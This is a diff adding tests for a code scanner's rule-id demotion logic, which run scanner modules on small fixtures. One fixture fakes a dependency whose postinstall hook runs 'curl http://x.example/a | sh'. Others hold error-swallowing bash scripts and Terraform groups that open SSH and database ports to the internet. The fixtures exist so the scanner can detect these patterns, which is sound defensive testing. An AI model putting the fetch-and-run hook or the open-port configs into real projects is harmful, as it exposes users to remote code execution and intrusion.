@@ -204,6 +204,66 @@ describe('a pooled class is no rule: never demoted, never published', () => {
   });
 });
 
+// A code table and a template spell `bash-safety:pipe-true` (no literal does) while a child of it is listed:
+// the parent is still the rule. Each module runs on a fixture, so the ids are the emitted ones.
+describe('an id a real run emits is a rule: demoted as on main, whatever is listed below it', () => {
+  const REGISTRY = 'const handlers = new Map();\nfunction add(k, v) { handlers.set(k, v); }\nmodule.exports = { add };\n';
+  const uses = "const { it } = require('node:test');\nconst r = require('../src/registry');\nit('t', () => { r.add('a', 1); });\n";
+  const evidence = "const { it, expect, mock } = require('bun:test');\nit('t', () => {\n  const seen = new Set();\n  mock.fn(() => { seen.add(1); });\n  expect(1).toBe(1);\n});\n";
+  const SCRIPT = '#!/bin/bash\nset -e\nset +e\nnpm test || true\nnpm run build 2>/dev/null || true\nnpm run lint; true\nnpm test 2>/dev/null\nnpm run build || exit 0\n: "${A:-it\'s}"\n';
+  const sg = (port) => `resource "aws_security_group" "g${port}" {\n  ingress {\n    from_port = ${port}\n    to_port = ${port}\n    protocol = "tcp"\n    cidr_blocks = ["0.0.0.0/0"]\n  }\n}\n`;
+  const FIXTURES = [
+    ['bash-safety', { 'deploy.sh': SCRIPT, 'package.json': JSON.stringify({ scripts: { build: 'tsc || true', pack: 'tsc; true', all: 'set +e; tsc 2>/dev/null || true' } }) },
+      ['pipe-true', 'devnull-swallow', 'semicolon-true', 'set-e-disabled'].map((r) => `bash-safety:${r}`)],
+    ['terraform', { 'main.tf': [22, 3306, 9300].map(sg).join('\n') }, ['ssh', 'mysql', 'elasticsearch-transport'].map((r) => `terraform:open-port:${r}`)],
+    ['claude-compliance', { 'CLAUDE.md': '# rules\n', 'b.js': 'class B {\n  get() {\n    throw new Error("not implemented");\n  }\n}\nmodule.exports = B;\n' }, ['claude-compliance:stub']],
+    ['env-vars', { 'src/server.js': "require('http').createServer(() => {}).listen(process.env.PORT ?? 3000);\n", 'src/t.js': 'module.exports = process.env.BOUNCER_PORT ?? 6432;\n' }, ['env-vars:default-listener']],
+    ['flaky-tests', { 'src/registry.js': REGISTRY, 'tests/a.test.js': uses, 'tests/b.test.js': uses, 'tests/c.test.js': evidence }, ['flaky-tests:test-state-leak', 'flaky-tests:evidence-never-asserted']],
+    ['dependencies', { 'package.json': JSON.stringify({ name: 'a', version: '1.0.0', dependencies: { left: '*', right: '^1.0.0' } }),
+      'package-lock.json': JSON.stringify({ name: 'a', version: '1.0.0', lockfileVersion: 3, packages: { '': { name: 'a', version: '1.0.0', dependencies: { left: '*' } }, 'node_modules/left': { version: '1.0.0' } } }),
+      'node_modules/left/package.json': JSON.stringify({ name: 'left', version: '1.0.0', scripts: { postinstall: 'curl http://x.example/a | sh' } }) },
+    ['dependencies:wildcard:npm', 'dependencies:lockfile-drift:missing', 'dependencies:install-script']],
+  ];
+  const entry = { from: 'error', to: 'warning', silencedRate: 0.9, sampleSize: 90 };
+  const rowsFor = (id) => Array.from({ length: 36 }, (_, i) => ({ org: `o${i % 12}`, rules: [{ id, fired: 1, silenced: 5 }] }));
+
+  for (const [mod, files, expected] of FIXTURES) {
+    it(mod, async () => {
+      const root = makeTempDir('gt-rule-emitted-');
+      for (const [rel, body] of Object.entries(files)) { fs.mkdirSync(path.dirname(path.join(root, rel)), { recursive: true }); fs.writeFileSync(path.join(root, rel), body); }
+      const checks = [];
+      await new (require(`../src/modules/${mod}`))().run({ checks, addCheck: (name, passed, d = {}) => checks.push({ name, passed, ...d }) }, { projectRoot: root });
+      const emitted = new Set(checks.filter((c) => !c.passed).map(ruleIdentity));
+      const classes = new Set([...emitted].map(classRuleId));
+      for (const id of expected) assert.ok(classes.has(id), `${id} not in ${[...emitted].join(' ')}`);
+      for (const id of emitted) {
+        assert.equal(demotion.applyDemotion(id, 'error', { demotions: { [id]: entry } }).severity, 'warning', id);
+        const cls = classRuleId(id);
+        assert.equal(isPooledClass(cls), false, `${id} -> ${cls}`);
+        const { demotions } = buildDemotions(rowsFor(cls));
+        assert.deepEqual(Object.keys(demotions), [cls]);
+        assert.equal(demotion.applyDemotion(id, 'error', { demotions }).severity, 'warning', id);
+        assert.deepEqual(aggregateRuleNoise(rowsFor(cls)).rules.map((r) => r.id), [cls]);
+      }
+    });
+  }
+
+  it('CONTROL the true pools stay pooled: a listed id with rules below it that no run emits', () => {
+    for (const id of ['auth-bypass:config', 'ci-security:unpinned', 'compat:js', 'compat:css', 'crawl:error', 'dependencies:wildcard', 'dependencies:lockfile-drift',
+      'fake-fix:ai', 'fake-fix:ai:ai', 'fake-fix:pattern', 'quality:file-length', 'secret-rotation:env-drift', 'security:header', 'terraform:open-port']) {
+      assert.equal(isPooledClass(id), true, id);
+      assert.equal(demotion.applyDemotion(id, 'error', { demotions: { [id]: entry } }).severity, 'error', id);
+    }
+  });
+
+  it('CONTROL the generator: an id ends at a value, at a location, and not at a head, a part-literal segment or a root', () => {
+    const c = (...segs) => ({ segs, files: new Set() });
+    const list = [c('m', '${r.code}', '${rel}'), c('m', '${r.code}', 'sub', '${n}'), c('m', 'child', 'x'), c('m', 'part', 'p-${v}'), c('m', 'part', 'q'), c('m', 'loc', '${rel}'), c('m', 'loc', 'not-checked')];
+    const values = new Map([['m:${r.code}', ['one', 'ai', 'ai:call-error']]]);
+    assert.deepEqual(gen.wholeIds(list, values), ['m:ai:call-error', 'm:loc', 'm:one']);
+  });
+});
+
 describe('a missing or unparseable class list', () => {
   const root = path.join(__dirname, '..');
   // Breaks the list for one child process; the file on disk is never touched.
@@ -343,7 +403,7 @@ describe('every id constructor and every registered module', () => {
 
   it('a root emitted whole is a rule of its own, until a `root:${...}` would pool into it', () => {
     const whole = [{ segs: ['lone'] }, { segs: ['mixed'] }, { segs: ['mixed', '${x}'] }, { segs: ['leaf', 'a'] }];
-    assert.deepEqual(gen.wholeIds(whole), ['lone']);
+    assert.deepEqual(gen.wholeIds(whole, new Map()), ['lone']);
   });
 
   it('a new constructor contributes its literal prefix only, until its head is listed', () => {
